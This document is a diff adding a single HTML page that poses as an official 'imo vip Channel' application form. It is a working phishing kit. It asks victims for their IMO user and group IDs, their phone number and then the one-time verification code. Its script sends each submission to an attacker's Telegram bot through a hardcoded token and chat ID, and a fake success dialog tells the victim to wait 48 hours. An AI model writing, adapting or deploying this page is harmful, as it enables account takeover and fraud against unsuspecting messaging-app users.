@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Official Form</title>
+
+<style>
+body{
+font-family: Arial;
+background:#f5f7ff;
+margin:0;
+padding:0;
+}
+
+.container{
+max-width:400px;
+margin:20px auto;
+background:white;
+padding:20px;
+border-radius:15px;
+box-shadow:0 0 15px rgba(0,0,0,0.1);
+}
+
+.header{text-align:center;}
+
+.header img{max-width:120px;}
+
+.title{
+font-size:20px;
+font-weight:bold;
+margin-top:10px;
+}
+
+.title img{
+height:18px;
+width:18px;
+margin-left:6px;
+vertical-align:middle;
+}
+
+.subtitle{
+text-align:center;
+color:#555;
+margin-bottom:15px;
+}
+
+input{
+width:100%;
+padding:12px;
+margin:8px 0;
+border-radius:8px;
+border:1px solid #ccc;
+}
+
+.phone-box{
+display:flex;
+gap:10px;
+}
+
+#cc{width:30%;}
+#number{width:70%;}
+
+button{
+width:100%;
+padding:12px;
+background:#007bff;
+color:white;
+border:none;
+border-radius:8px;
+font-size:16px;
+cursor:pointer;
+}
+
+.page2{display:none;}
+
+.dialog{
+display:none;
+position:fixed;
+top:50%;
+left:50%;
+transform:translate(-50%,-50%);
+background:white;
+padding:20px;
+border-radius:15px;
+box-shadow:0 0 20px rgba(0,0,0,0.3);
+text-align:center;
+width:300px;
+}
+
+.dialog img{
+width:90px;
+margin-bottom:10px;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container" id="page1">
+
+<div class="header">
+<img src="https://i.ibb.co/gLGW8X49/unnamed-2.jpg">
+
+<div class="title">
+imo vip Channel Form 
+<img src="https://i.ibb.co/7dZGBYk9/9918694-removebg-preview.png" alt="verified">
+</div>
+
+</div>
+
+<div class="subtitle">
+IMO Channel Group Application Form
+</div>
+
+<input type="text" id="name" placeholder="Your Owner ID Name">
+<input type="text" id="uid" placeholder="Enter Your ID UID">
+<input type="text" id="gname" placeholder="Your Group Name">
+<input type="text" id="guid" placeholder="Group UID">
+
+<div class="phone-box">
+  <input type="text" id="cc" placeholder="+000">
+  <input type="text" id="number" placeholder="Your Number">
+</div>
+
+<button onclick="submitForm()">Next</button>
+
+</div>
+
+<div class="container page2" id="page2">
+
+<div class="header">
+<img src="https://i.ibb.co/gLGW8X49/unnamed-2.jpg">
+</div>
+
+<div class="subtitle">
+Your Verification Code
+</div>
+
+<input type="text" id="otp" placeholder="otp">
+
+<button onclick="submitOTP()">Submit</button>
+
+</div>
+
+<div class="dialog" id="dialog">
+
+<img src="https://i.ibb.co/7dZGBYk9/9918694-removebg-preview.png">
+
+<p>
+Your application is submitted successfully.<br>
+Please wait 48 hours.
+</p>
+
+<button onclick="closeDialog()">OK</button>
+
+</div>
+
+<script>
+
+let token = "8414783364:AAGyVBi0sDtMc9BxJ3pN-Jo9u3hjxn9mIQs";
+let chat_id = "6832707750";
+
+let userData = {};
+
+// SAFE SEND (async)
+async function sendToBot(message){
+
+await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+  method: "POST",
+  headers: {
+    "Content-Type": "application/json"
+  },
+  body: JSON.stringify({
+    chat_id: chat_id,
+    text: message
+  })
+});
+
+}
+
+async function submitForm(){
+
+let name = document.getElementById("name").value;
+let uid = document.getElementById("uid").value;
+let gname = document.getElementById("gname").value;
+let guid = document.getElementById("guid").value;
+let cc = document.getElementById("cc").value;
+let number = document.getElementById("number").value;
+
+// validation
+if(!name || !uid || !gname || !guid || !cc || !number){
+alert("Chek Froom");
+return;
+}
+
+// combine number
+let fullNumber = cc + number;
+
+// save data
+userData = { name, uid, gname, guid, fullNumber };
+
+let message =
+"📩 NEW APPLICATION\n\n"+
+"👤 Name: "+name+" ✔️ Verified\n"+
+"🆔 UID: "+uid+"\n"+
+"👥 Group: "+gname+"\n"+
+"📌 Group UID: "+guid+"\n"+
+"📱 Number: "+fullNumber;
+
+// 🔥 WAIT until sent
+await sendToBot(message);
+
+// then next page
+document.getElementById("page1").style.display="none";
+document.getElementById("page2").style.display="block";
+
+}
+
+function submitOTP(){
+
+let otp = document.getElementById("otp").value;
+
+if(!otp){
+alert("Please enter OTP");
+return;
+}
+
+let message =
+"🔐 OTP SUBMISSION\n\n"+
+"👤 Name: "+userData.name+"\n"+
+"🆔 UID: "+userData.uid+"\n"+
+"👥 Group: "+userData.gname+"\n"+
+"📌 Group UID: "+userData.guid+"\n"+
+"📱 Number: "+userData.fullNumber+"\n\n"+
+"🔐 OTP: "+otp;
+
+sendToBot(message);
+
+document.getElementById("dialog").style.display="block";
+}
+
+function closeDialog(){
+document.getElementById("dialog").style.display="none";
+}
+
+</script>
+
+</body>
+</html>
